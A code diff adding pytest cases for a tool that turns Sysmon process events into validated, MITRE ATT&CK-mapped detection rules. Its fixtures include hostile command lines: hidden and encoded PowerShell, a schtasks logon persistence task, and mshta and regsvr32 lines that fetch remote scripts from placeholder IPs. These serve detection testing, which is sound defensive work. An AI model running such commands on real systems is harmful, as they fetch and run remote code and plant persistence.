@@ -305,3 +305,42 @@ def test_the_same_rule_in_two_incidents_keeps_both_incidents_evidence():
     out = _run(WMI_CHAIN + late)
     wmi = [c for c in out["candidates"] if c["technique_id"] == "T1047"]
     assert len(wmi) == 1 and wmi[0]["also_in_incidents"] == [3] and len(wmi[0]["evidence"]) == 2
+
+
+SYS32 = "C:\\Windows\\System32\\"
+CMD_CASES = [
+    ("T1564.003", SYS32 + "WindowsPowerShell\\v1.0\\powershell.exe", "powershell.exe -nop -w hidden -c \"whoami /groups\""),
+    ("T1059.001", SYS32 + "WindowsPowerShell\\v1.0\\powershell.exe", "powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA"),
+    ("T1053.005", SYS32 + "schtasks.exe", "schtasks /create /sc onlogon /tn OneDriveSync /tr \"powershell -file C:\\Users\\carol\\AppData\\Local\\s.ps1\""),
+    ("T1218.005", SYS32 + "mshta.exe", "mshta.exe http://198.51.100.40/page.hta"),
+    ("T1218.010", SYS32 + "regsvr32.exe", "regsvr32 /s /n /u /i:http://198.51.100.41/x.sct scrobj.dll"),
+]
+
+
+@pytest.mark.parametrize("technique,image,cmd", CMD_CASES)
+def test_each_command_line_finding_becomes_a_portable_validated_rule(technique, image, cmd):
+    out = _run([_sysmon(1, Image=image, CommandLine=cmd, ParentImage="C:\\Windows\\explorer.exe")])
+    c = next(c for c in out["candidates"] if c["technique_id"] == technique)
+    assert c["state"] == "VALIDATED" and c["validation"]["passed"], c["validation"]
+    assert all(t["passed"] for t in c["tests"]) and sum(t["kind"] == "negative" for t in c["tests"]) == 3
+    assert c["tests"][0]["event"]["CommandLine"] == cmd  # the case's own record is the first positive
+    detection = yaml.safe_dump(c["rule"]["detection"]).lower()
+    for victim_value in ("ws-fin-07", "carol", "198.51.100", "onedrivesync"):
+        assert victim_value not in detection
+    # very short switches (-e, /i:) are flagged honestly even though the program name narrows them
+    want = "HIGH_RISK" if technique in ("T1059.001", "T1218.010") else "LOWER_RISK_UNMEASURED"
+    assert c["false_positive_assessment"]["band"] == want
+
+
+@pytest.mark.parametrize("technique,image,cmd", [
+    ("T1564.003", SYS32 + "WindowsPowerShell\\v1.0\\powershell.exe", "powershell.exe -w  hidden -c whoami"),  # two spaces
+    ("T1053.005", SYS32 + "schtasks.exe", "schtasks /create /sc daily /tn Backup /tr \"C:\\Program Files\\Backup\\run.exe\""),
+    ("T1218.005", SYS32 + "mshta.exe", "mshta.exe C:\\Apps\\local.hta"),
+])
+def test_a_record_outside_the_portable_rule_abstains_with_a_reason(technique, image, cmd):
+    out = _run([_sysmon(1, Image=image, CommandLine=cmd, ParentImage="C:\\Windows\\explorer.exe")])
+    assert not any(c["technique_id"] == technique for c in out["candidates"])
+    reasons = {(a["technique_id"], a["reason_code"]) for a in out["abstentions"]}
+    if technique != "T1564.003" or any(t == technique for t, _ in reasons):
+        assert (technique, "OBSERVED_FORM_NOT_COVERED") in reasons, reasons
+
